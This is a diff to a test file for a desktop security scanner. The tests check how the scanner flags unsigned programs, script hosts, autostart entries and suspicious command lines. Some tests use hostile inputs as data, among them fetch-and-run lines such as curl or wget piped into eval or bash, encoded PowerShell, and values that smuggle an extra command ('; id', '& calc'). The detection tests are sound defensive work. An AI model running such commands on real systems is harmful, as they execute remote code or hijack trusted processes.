@@ -846,7 +846,7 @@ test('the script a running host names is judged', async () => {
   assert.ok(f, JSON.stringify(r.findings));
   assert.ok(ids(f).includes('unsigned'));
   assert.deepEqual(f.evidence.processes.map((p) => p.pid), [host.pid]);
-  assert.ok(!types(f).includes('stop-process')); // the process is a program of Windows
+  assert.equal(f.actions.find((a) => a.type === 'stop-process').scriptHost, true);
   assert.match(f.title, /1 process running/);
 });
 
@@ -947,7 +947,8 @@ const installed = (name, installDir, over = {}) => ({ name, publisher: 'x', vers
 test('uninstall is the deepest owner, never a shared folder, and none when two own it', async () => {
   const file = 'C:\\Program Files\\Vendor\\App\\bg.exe';
   const uninstall = async (programs) => {
-    const r = await world({ programs, procs: [proc(file)], sigs: { [file]: UNSIGNED } });
+    const p = proc(file);
+    const r = await world({ programs, procs: [p], ports: [listen(p)], sigs: { [file]: UNSIGNED } });
     return byPath(r, file).actions.filter((a) => a.type === 'uninstall').map((a) => a.name);
   };
   for (const dir of ['C:\\Program Files', 'C:\\Windows', 'C:\\', H('AppData'), H('AppData\\Roaming'), HOME, 'C:\\ProgramData']) {
@@ -976,7 +977,7 @@ test('a certificate nobody trusts never lowers a result below the unsigned one',
   assert.equal(byPath(one, plain).severity, 'suspicious');
 });
 
-test('linux: a program of no package running from a temporary folder is worth a look', async () => {
+test('linux: a program of no package running from a temporary folder is suspicious', async () => {
   const run = (file, reason) => world({
     ctxOver: { platform: 'linux', home: '/home/a', env: {}, fs: memFs({ [file]: 1 }), scope: ['/'] },
     procs: [{ pid: 5, ppid: null, name: path.posix.basename(file), path: file, commandLine: file, user: 'a', startedAt: STARTED }],
@@ -984,7 +985,7 @@ test('linux: a program of no package running from a temporary folder is worth a 
   });
   for (const file of ['/tmp/a', '/dev/shm/a', '/var/tmp/a']) {
     const r = await run(file, 'not-packaged');
-    assert.deepEqual(r.findings.map((f) => [f.severity, ...ids(f)]), [['look', 'unpackaged-in-temp']], file);
+    assert.deepEqual(r.findings.map((f) => [f.severity, ...ids(f)]), [['suspicious', 'unpackaged-in-temp', 'user-writable-location']], file);
   }
   assert.deepEqual((await run('/opt/a', 'not-packaged')).findings, []);
   assert.deepEqual((await run('/tmp/a', 'check-failed')).findings.map(ids), [['user-writable-location']]);
@@ -1045,4 +1046,176 @@ test('identical explanations are printed once', async () => {
   const r = await world({ procs: [proc('C:\\apps\\a.exe'), proc('C:\\apps\\b.exe')], sigs: { 'C:\\apps\\a.exe': UNSIGNED, 'C:\\apps\\b.exe': UNSIGNED } });
   assert.equal(r.findings.length, 2);
   assert.equal(renderSecurity(r).split('Why: ').length, 2);
+});
+
+// ---------------------------------------------------------------- fix round 2
+
+const { winCommand } = require('../lib/scan/security/command');
+const fromLine = (command, over = {}) => {
+  const run = winCommand(command, ENV);
+  return auto('x', { name: 'Wrapped', command, path: run.path, target: run.target, mentions: run.mentions, chained: run.chained, uncertain: run.uncertain, ...over });
+};
+
+test('R1: a running or loaded file with a script name is an image and is judged', async () => {
+  for (const name of ['evil.js', 'evil.py', 'evil.vbs', 'evil.jar', 'evil.ps1', 'evil.bat']) {
+    const file = `C:\\stuff\\${name}`;
+    const p = proc(file);
+    const r = await world({ procs: [p], ports: [listen(p)], sigs: { [file]: UNSIGNED } });
+    assert.ok(byPath(r, file) && ids(byPath(r, file)).includes('unsigned'), name);
+    const unreadable = await world({ procs: [proc(file)] });
+    assert.deepEqual(notChecked(unreadable), [name], name);
+  }
+  // a program that runs under a .ps1 name and starts by itself is not a PowerShell script
+  const odd = 'C:\\stuff\\run.ps1';
+  const started = await world({ procs: [proc(odd)], entries: [auto(odd)], sigs: { [odd]: UNSIGNED } });
+  assert.ok(ids(byPath(started, odd)).includes('autostart-unsigned'));
+  const lib = H('AppData\\Roaming\\x.js');
+  const r = await world({ entries: [auto(RUNDLL, { target: lib })], sigs: { [lib]: UNSIGNED, [RUNDLL]: MS } });
+  assert.ok(ids(byPath(r, lib)).includes('unsigned'));
+  // a service that hands a script to node is not loading a library
+  const node = 'C:\\Program Files\\nodejs\\node.exe';
+  const js = H('AppData\\Roaming\\bot.js');
+  const s = await world({ entries: [auto(node, { kind: 'service', target: js, reenable: { stateKnown: true } })], sigs: { [node]: signed('OpenJS Foundation'), [js]: UNSIGNED } });
+  assert.deepEqual(ids(byPath(s, js)), ['user-writable-location']);
+});
+
+test('R2: a script a running host names that is not there is said', async () => {
+  const vbs = H('AppData\\Local\\Temp\\e.vbs');
+  const r = await world({ procs: [proc(WSCRIPT, { commandLine: `wscript "${vbs}"` })], sigs: { [WSCRIPT]: MS }, files: {} });
+  assert.equal(r.partial, true);
+  assert.ok(note(r, /1 script a running script host names is not there.*e\.vbs/), r.notes.join('|'));
+  assert.doesNotMatch(renderSecurity(r), /^No findings\.$/m);
+});
+
+test('R3: finding ids are unique', async () => {
+  const task = auto(PS, { kind: 'scheduled-task', name: 'Two', location: '\\', suspect: 'encoded PowerShell', reenable: { stateKnown: true } });
+  const r = await world({ entries: [task, { ...task, command: 'powershell -enc ***' }], sigs: { [PS]: MS } });
+  assert.equal(r.findings.length, 1);
+  assert.equal(r.findings[0].actions[0].entries.length, 1);
+  assert.equal(r.findings[0].evidence.autostart.length, 2);
+  const line = { address: '203.0.113.9', names: ['paypal.com'], line: '203.0.113.9 paypal.com', lineNumber: 3 };
+  const h = await world({ hosts: [line, { ...line, lineNumber: 9 }] });
+  assert.equal(new Set(h.findings.map((f) => f.id)).size, 2);
+  const again = await world({ hosts: [line, { ...line, lineNumber: 9 }] });
+  assert.deepEqual(again.findings.map((f) => f.id), h.findings.map((f) => f.id));
+});
+
+test('R4: a wrapped script host start is still a script a host runs', async () => {
+  const vbs = H('AppData\\Roaming\\e.vbs');
+  for (const command of [`cmd /c wscript.exe "${vbs}"`, `cmd /c start /min wscript "${vbs}"`, `conhost --headless wscript "${vbs}"`]) {
+    const entry = fromLine(command);
+    const r = await world({ entries: [entry], sigs: { [vbs]: UNSIGNED, [`${SYS}cmd.exe`]: MS, [`${SYS}conhost.exe`]: MS } });
+    assert.equal((byPath(r, vbs) || {}).severity, 'likely', command);
+  }
+  for (const ext of ['vbe', 'wsf', 'wsh', 'hta']) {
+    const file = H(`AppData\\Roaming\\e.${ext}`);
+    const r = await world({ entries: [auto(`${SYS}cmd.exe`, { mentions: [file], uncertain: true })], sigs: { [file]: UNSIGNED } });
+    assert.equal((byPath(r, file) || {}).severity, 'likely', ext);
+  }
+  const js = H('AppData\\Roaming\\e.js');
+  const r = await world({ entries: [auto(`${SYS}cmd.exe`, { mentions: [js], uncertain: true })], sigs: { [js]: UNSIGNED } });
+  assert.deepEqual(ids(byPath(r, js)), ['user-writable-location']);
+});
+
+test('R5: password manager browser helpers are ordinary', async () => {
+  const chrome = 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe';
+  const cmd = `${SYS}cmd.exe`;
+  const flagged = async (commandLine) => {
+    const p = proc(chrome);
+    const r = await world({ procs: [p, proc(cmd, { ppid: p.pid, commandLine })], sigs: { [chrome]: signed('Google LLC'), [cmd]: MS } });
+    return r.findings.some((f) => ids(f).includes('parent-mismatch'));
+  };
+  const pipes = '< \\\\.\\pipe\\LOCAL\\chrome.nativeMessaging.in.a > \\\\.\\pipe\\LOCAL\\chrome.nativeMessaging.out.a';
+  assert.equal(await flagged(`${cmd} /d /s /c ""C:\\h\\host.bat" chrome-extension://abc/ --parent-window=0" < \\\\.\\pipe\\a > \\\\.\\pipe\\b`), false);
+  assert.equal(await flagged(`${cmd} /d /s /c ""C:\\h\\host.bat" chrome-extension://abc/ --parent-window=0" ${pipes}`), false);
+  assert.equal(await flagged('/bin/bash /h/Library/Application Support/Tool/host.sh chrome-extension://abc/'), false);
+  for (const bad of ['/bin/bash /h/host.sh --eval chrome-extension://abc/', '/bin/bash /h/host.sh ; id chrome-extension://abc/', '/bin/bash -c /usr/bin/curl https://x.invalid chrome-extension://abc/',
+    '/bin/bash /h/host.shchrome-extension://abc/', '/bin/bash /h/host.sh chrome-extension://abc/ && id',
+    `${cmd} /c ""C:\\h\\host.bat" chrome-extension://abc/" & calc`, `${cmd} /c ""C:\\h\\host.bat" chrome-extension://abc/ & calc"`]) {
+    assert.equal(await flagged(bad), true, bad);
+  }
+});
+
+test('R6: keeping a download is not running it, and -e after -File is the script\'s own', () => {
+  const { suspect } = require('../lib/scan/security/suspect');
+  const b64 = 'aQBlAHgAIABmAG8AbwBiAGEAcgA=';
+  for (const ok of ['bash -c "IP=$(curl -s https://x.invalid/ip); echo $IP"', 'IP=$(curl -s https://x.invalid/ip); echo $IP',
+    `powershell -File C:\\a.ps1 -e ${b64}`, `powershell -c Get-Thing -e ${b64}`]) assert.equal(suspect(ok), null, ok);
+  for (const bad of ['eval "$(curl -s https://x.invalid)"', 'bash <(curl -s https://x.invalid)', 'sh -c "$(wget -qO- https://x.invalid)"', `cmd /c powershell -e ${b64}`]) {
+    assert.ok(suspect(bad), bad);
+  }
+});
+
+test('R7: more processes than are listed are counted', async () => {
+  const file = H('AppData\\Roaming\\t.exe');
+  const r = await world({ procs: Array.from({ length: 60 }, () => proc(file)), sigs: { [file]: UNSIGNED } });
+  const f = byPath(r, file);
+  assert.match(f.title, /50 of 60 processes running/);
+  assert.equal(f.actions.find((a) => a.type === 'stop-process').processes.length, 50);
+});
+
+test('R8: Common Files and the users folder are nobody\'s install folder', async () => {
+  const users = path.win32.dirname(HOME);
+  for (const [dir, file] of [['C:\\Program Files\\Common Files', 'C:\\Program Files\\Common Files\\v\\a.exe'], [users, H('v\\a.exe')]]) {
+    const p = proc(file);
+    const r = await world({ programs: [installed('Greedy', dir, { machine: true })], procs: [p], ports: [listen(p)], sigs: { [file]: UNSIGNED } });
+    assert.deepEqual(byPath(r, file).actions.filter((a) => a.type === 'uninstall'), [], dir);
+  }
+});
+
+test('R9: a command that was not judged is listed with its pid and masked command', async () => {
+  const p = proc(PS, { commandLine: 'powershell.exe -Command Get-Thing -Password Zq9SECRET' });
+  const r = await world({ procs: [p], sigs: { [PS]: MS } });
+  const item = r.notChecked.find((x) => x.why.includes('not judged'));
+  assert.equal(item.pid, p.pid);
+  assert.match(item.command, /^powershell\.exe -Command/);
+  assert.doesNotMatch(JSON.stringify(r), /Zq9SECRET/);
+  assert.match(renderSecurity(r), /report --json/);
+});
+
+test('R9: report prints a security run again', async (t) => {
+  const { startRun, runDir } = require('../lib/runs');
+  const env = { PC_CARE_HOME: path.join(tmpHome(t), 'data') };
+  const run = startRun({ env, sessionId: 's1', skill: 'security-scan', scope: [HOME], now: new Date() });
+  fs.writeFileSync(path.join(runDir(env, run.id), 'findings.json'), JSON.stringify({ findings: [], notes: [], notChecked: [{ name: 'a.exe', why: 'w' }], partial: false }));
+  const call = async (argv) => {
+    const out = [];
+    const code = await main(argv, { env, stdout: { write: (s) => out.push(s) }, stderr: { write: () => {} } });
+    return [code, out.join('')];
+  };
+  const [code, text] = await call(['report', '--session', 's1']);
+  assert.equal(code, 0);
+  assert.match(text, /not an antivirus verdict/);
+  assert.deepEqual(JSON.parse((await call(['report', '--session', 's1', '--json']))[1]).notChecked, [{ name: 'a.exe', why: 'w' }]);
+});
+
+test('L2: a script host running a judged script can be stopped, exactly the shown processes', async () => {
+  const vbs = H('AppData\\Roaming\\w.vbs');
+  const line = `"${WSCRIPT}" "${vbs}"`;
+  const hosts = [proc(WSCRIPT, { commandLine: line }), proc(WSCRIPT, { commandLine: line })];
+  const r = await world({ procs: [...hosts, proc(WSCRIPT, { commandLine: 'wscript' })], sigs: { [WSCRIPT]: MS, [vbs]: UNSIGNED }, files: { [vbs]: 1 } });
+  const f = byPath(r, vbs);
+  const stop = f.actions.find((a) => a.type === 'stop-process');
+  assert.deepEqual([stop.scriptHost, stop.path, stop.reversible], [true, vbs, false]);
+  assert.deepEqual(stop.processes.map((p) => [p.pid, p.path]), hosts.map((p) => [p.pid, WSCRIPT]));
+  assert.deepEqual(stop.processes.map((p) => p.pid), f.evidence.processes.map((p) => p.pid));
+  assert.equal(r.findings.length, 1);
+  // a library is not a script: its host is left alone
+  const dll = H('AppData\\Roaming\\e.dll');
+  const d = await world({ procs: [proc(RUNDLL, { commandLine: `rundll32 "${dll}",Run` })], sigs: { [RUNDLL]: MS, [dll]: UNSIGNED }, files: { [dll]: 1 } });
+  assert.ok(!types(byPath(d, dll)).includes('stop-process'));
+  const { summarizePlan } = require('../lib/plan');
+  assert.match(summarizePlan({ items: [{ action: stop, title: f.title, sizeBytes: 0 }] }), /script host.*w\.vbs/);
+});
+
+test('L3: no uninstall on a finding only worth a look, except a new program itself', async () => {
+  const dir = 'C:\\Program Files\\Invented';
+  const file = `${dir}\\bg.exe`;
+  const programs = [installed('Invented', dir)];
+  const look = await world({ programs, procs: [proc(file)], sigs: { [file]: UNSIGNED } });
+  assert.equal(byPath(look, file).severity, 'look');
+  assert.ok(!types(byPath(look, file)).includes('uninstall'));
+  const p = proc(file);
+  const more = await world({ programs, procs: [p], ports: [listen(p)], sigs: { [file]: UNSIGNED } });
+  assert.ok(types(byPath(more, file)).includes('uninstall'));
 });
